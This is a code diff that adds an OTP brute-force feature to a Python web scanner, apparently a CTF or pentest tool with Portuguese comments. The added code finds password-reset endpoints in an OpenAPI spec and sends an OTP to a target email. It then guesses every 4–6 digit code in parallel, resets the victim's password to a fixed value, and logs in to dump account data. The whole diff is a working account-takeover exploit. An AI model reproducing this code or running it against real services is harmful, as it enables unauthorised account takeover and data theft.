@@ -2881,6 +2881,122 @@ def login_and_dump(sc, login_ep, email, password, spec):
                 print("      " + red(bold("exposto: " + "; ".join(str(x) for x in sens[:6]))))
 
 
+# ----------------------------------------------------------------------------
+# --brute-otp: reset de senha via OTP com baixa entropia e sem rate-limit
+# (outra face do Broken Authentication, CWE-307 / CWE-640). Em vez de
+# adivinhar a senha do usuario, aciona o reset e adivinha o codigo OTP
+# (normalmente 4-6 digitos), que tem uma faixa muito menor.
+# ----------------------------------------------------------------------------
+
+def find_otp_endpoints(spec):
+    """Acha os endpoints de reset de senha por OTP: o(s) que enviam o
+    codigo ('.../otps' ou summary 'Sends...OTP') e o que confirma
+    ('.../resets' plain ou summary 'Confirms...password'). Resolve o
+    corpo JSON de cada um pra achar os nomes dos campos."""
+    send_eps, confirm_ep = [], None
+    for path, methods in (spec.get("paths") or {}).items():
+        if "reset" not in path.lower() and "otp" not in path.lower():
+            continue
+        for method, op in methods.items():
+            if method.lower() != "post":
+                continue
+            text = (path + " " + (op.get("summary") or "")).lower()
+            fields = {}
+            try:
+                body = op.get("requestBody", {})
+                content = (body.get("content") or {}).get("application/json", {})
+                schema = _resolve_openapi_schema(spec, content.get("schema", {}))
+                for name in (schema.get("properties") or {}):
+                    low = name.lower()
+                    if "email" in low:
+                        fields["email"] = name
+                    elif "phone" in low or "sms" in low:
+                        fields["phone"] = name
+                    elif "otp" in low or "code" in low:
+                        fields["otp"] = name
+                    elif "newpassword" in low.replace("_", "") or ("password" in low and "old" not in low
+                                                                   and "current" not in low):
+                        fields["new_password"] = name
+            except Exception:
+                pass
+            ep = {"path": path, "method": "POST", "fields": fields}
+            if "otp" in text and ("send" in text or path.lower().endswith(("-otps", "/otps"))):
+                send_eps.append(ep)
+            elif "confirm" in text or ("reset" in text and "otp" not in path.lower().split("/")[-1]):
+                confirm_ep = confirm_ep or ep
+    return send_eps, confirm_ep
+
+
+def trigger_otp_send(sc, send_eps, email):
+    """Dispara o envio do OTP (por e-mail de preferencia)."""
+    for ep in send_eps:
+        if ep["fields"].get("phone") and not ep["fields"].get("email"):
+            continue  # pula o de SMS se tiver o de email disponivel
+        field = ep["fields"].get("email") or "Email"
+        url = sc.origin + ep["path"]
+        r = sc.http.request(url, method="POST", raw_body=json.dumps({field: email}),
+                            headers={"Content-Type": "application/json"})
+        if r and not r.error:
+            print(dim("    [.] OTP solicitado em %s (HTTP %s)" % (ep["path"], r.status)))
+            return True
+    return False
+
+
+def brute_otp(sc, confirm_ep, email, new_password, digits=4, threads=20):
+    """Adivinha o codigo OTP (faixa pequena: 10**digits) e, ao achar,
+    confirma o reset com a nova senha."""
+    if not confirm_ep:
+        print(red("[!] Nao achei o endpoint que confirma o reset (.../resets)"))
+        return None
+    fields = confirm_ep["fields"]
+    email_f = fields.get("email") or "Email"
+    otp_f = fields.get("otp") or "Otp"
+    pass_f = fields.get("new_password") or "NewPassword"
+    url = sc.origin + confirm_ep["path"]
+
+    def post(code):
+        body = {email_f: email, otp_f: code, pass_f: new_password}
+        return sc.http.request(url, method="POST", raw_body=json.dumps(body),
+                               headers={"Content-Type": "application/json"})
+
+    probe = post("0" * digits if digits != 4 else "9999")  # chute obviamente errado
+    fail_sig = (probe.text or "")[:200] if probe and not probe.error else None
+    fail_status = probe.status if probe and not probe.error else None
+    total = 10 ** digits
+    print(bold(blue("[*] Brute-force de OTP (%d digitos, %d combinacoes) em %s"
+                    % (digits, total, confirm_ep["path"]))))
+
+    def attempt(n):
+        code = str(n).zfill(digits)
+        r = post(code)
+        if r is None or r.error:
+            return None
+        if fail_sig is not None and (r.text or "")[:200] == fail_sig and r.status == fail_status:
+            return None
+        if r.status not in (200, 201):
+            return None
+        return (code, r)
+
+    found = None
+    with concurrent.futures.ThreadPoolExecutor(max_workers=threads) as ex:
+        for res in ex.map(attempt, range(total)):
+            if res:
+                found = res
+                break
+    if found:
+        code, r = found
+        print(red(bold("  [+] OTP ACHADO: %s -- senha resetada pra '%s'" % (code, new_password))))
+        sc.add_finding(template="otp-bruteforce", name="Reset de senha via OTP fraco e sem rate-limit",
+                       severity="critical", type="broken-auth", cve=None,
+                       reference=["CWE-307", "CWE-640", "CWE-640"], matched_at=url,
+                       evidence="OTP de %d digitos adivinhado (%s) pra %s" % (digits, code, email),
+                       tags=["auth", "broken-auth", "otp"])
+        sc._print_hit(sc.findings[-1])
+    else:
+        print(dim("    OTP nao encontrado na faixa de %d digitos" % digits))
+    return found
+
+
 def main():
     ap = argparse.ArgumentParser(
         description="geas - scanner web por templates (CTF / pentest autorizado)",
@@ -2941,6 +3057,13 @@ def main():
                     help="filtra qual endpoint de login usar quando ha mais de um (ex: 'customers' ou 'suppliers')")
     ap.add_argument("--brute-max", type=int, default=20000,
                     help="limite de tentativas no --brute-login (padrao 20000)")
+    ap.add_argument("--brute-otp", metavar="EMAIL",
+                    help="Broken Authentication via reset de senha (CWE-307/640): dispara o envio "
+                         "do OTP pra esse email e adivinha o codigo (requer --openapi)")
+    ap.add_argument("--otp-digits", type=int, default=4,
+                    help="tamanho do codigo OTP a adivinhar (padrao 4; 6 digitos = 1 milhao de tentativas)")
+    ap.add_argument("--new-password", default="Geas!Reset123",
+                    help="senha nova a definir ao achar o OTP (padrao Geas!Reset123)")
     ap.add_argument("--no-native", action="store_true",
                     help="nao roda as checagens nativas (CSRF, JWT, auth, IDOR de caminho, etc.)")
     ap.add_argument("--test", action="store_true",
@@ -3068,6 +3191,22 @@ def main():
                                         threads=args.threads, max_attempts=args.brute_max)
                     for email, pw, _r in found:
                         login_and_dump(sc, login_ep, email, pw, spec)
+                    print()
+        if args.brute_otp:
+            if not spec:
+                print(red("[!] --brute-otp precisa de --openapi (pra achar os endpoints de reset)"))
+            else:
+                send_eps, confirm_ep = find_otp_endpoints(spec)
+                if not send_eps and not confirm_ep:
+                    print(red("[!] Nao achei endpoints de reset de senha (.../resets) na spec"))
+                else:
+                    trigger_otp_send(sc, send_eps, args.brute_otp)
+                    found = brute_otp(sc, confirm_ep, args.brute_otp, args.new_password,
+                                      digits=args.otp_digits, threads=args.threads)
+                    if found:
+                        login_ep = find_login_endpoint(spec, only_path=args.brute_login_path)
+                        if login_ep:
+                            login_and_dump(sc, login_ep, args.brute_otp, args.new_password, spec)
                     print()
         sc.run_param_mining()
         if sc.do_templates:
